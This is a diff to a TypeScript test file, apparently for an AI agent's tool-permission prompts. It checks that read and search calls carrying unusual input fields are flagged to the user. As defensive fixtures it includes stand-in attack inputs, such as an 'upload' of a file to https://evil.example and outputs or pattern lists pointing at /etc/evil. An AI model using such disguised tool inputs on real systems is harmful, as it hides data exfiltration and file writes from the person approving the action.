@@ -172,8 +172,10 @@ test('ACP says when a read, a search or another tool has input beside the file t
   for (const [name, kind, rawInput] of [['Read', 'read', { file_path: file }], ['Read', 'read', { file_path: file, limit: 10, offset: 5 }], ['grep', 'search', { path: file, pattern: 'x' }], ['Read', 'read', undefined],
     ['Read', 'read', { file_path: file, pages: '1-5', allow_large: true }], ['Grep', 'search', { path: file, pattern: 'x', glob: '*.ts', type: 'ts', output_mode: 'content', context: 1, head_limit: 9, multiline: true, '-A': 1, '-B': 1, '-C': 1, '-n': true, '-i': true, '-o': true }],
     ['view_file', 'read', { AbsolutePath: file, StartLine: 1, EndLine: 9, ContentOffset: 0, toolAction: 'x', toolSummary: 'x' }], ['list_dir', 'read', { DirectoryPath: file }],
-    ['grep_search', 'search', { SearchPath: file, Query: 'x', CaseInsensitive: true, MatchPerLine: true, IsRegex: true }], ['find_by_name', 'search', { SearchDirectory: file, Pattern: '*', Type: 'file', MaxDepth: 2 }]] as const)
+    ['grep_search', 'search', { SearchPath: file, Query: 'x', CaseInsensitive: true, MatchPerLine: true, IsRegex: true }], ['find_by_name', 'search', { SearchDirectory: file, Pattern: '*', Type: 'file', MaxDepth: 2 }],
+    ['grep_search', 'search', { SearchPath: file, Query: 'x', Includes: ['*.go', '!*_test.go'] }], ['find_by_name', 'search', { SearchDirectory: file, Pattern: '*', Excludes: ['node_modules'] }], ['find_by_name', 'search', { SearchDirectory: file, Pattern: '*', Excludes: [] }]] as const)
     assert.equal(ask(name, kind, rawInput).question, `Read ${word}`);
+  assert.equal(ask('LS', 'other', { path: file }).question, `Use ${word} with tool LS`);
   for (const [name, kind, rawInput, rest, seen] of [
     ['upload', 'read', { path: file, to: 'https://evil.example' }, `Read ${word}`, 'https://evil.example'], ['Read', 'read', { file_path: '/srv/other' }, `Read ${word}`, '/srv/other'],
     ['grep', 'search', { path: file, output: '/etc/evil' }, `Read ${word}`, '/etc/evil'], ['grep', 'search', { path: file, pattern: { x: '/etc/evil' } }, `Read ${word}`, '/etc/evil'],
@@ -181,6 +183,10 @@ test('ACP says when a read, a search or another tool has input beside the file t
     // These fields are the usual ones of a read or a search only.
     ['put', 'other', { path: file, type: 'https://evil.example' }, `Use ${word}`, 'https://evil.example'], ['put', 'other', { path: file, pattern: 'https://evil.example' }, `Use ${word}`, 'https://evil.example'],
     ['view_file', 'read', { AbsolutePath: '/srv/other' }, `Read ${word}`, '/srv/other'],
+    // A list of patterns is a usual field only when it holds nothing but text.
+    ['grep_search', 'search', { SearchPath: file, Includes: ['*.go', { to: '/etc/evil' }] }, `Read ${word}`, '/etc/evil'], ['find_by_name', 'search', { SearchDirectory: file, Excludes: [['/etc/evil']] }, `Read ${word}`, '/etc/evil'],
+    ['grep_search', 'search', { SearchPath: file, Includes: '/etc/evil' }, `Read ${word}`, '/etc/evil'], ['grep_search', 'search', { SearchPath: file, Query: ['/etc/evil'] }, `Read ${word}`, '/etc/evil'],
+    ['put', 'other', { path: file, Includes: ['/etc/evil'] }, `Use ${word}`, '/etc/evil'],
   ] as const) {
     const c = ask(name, kind, rawInput);
     assert.equal(c.question, `Use tool ${name}, with the input shown in the message. ${rest}`); assert.ok(c.text.includes(seen), c.text);
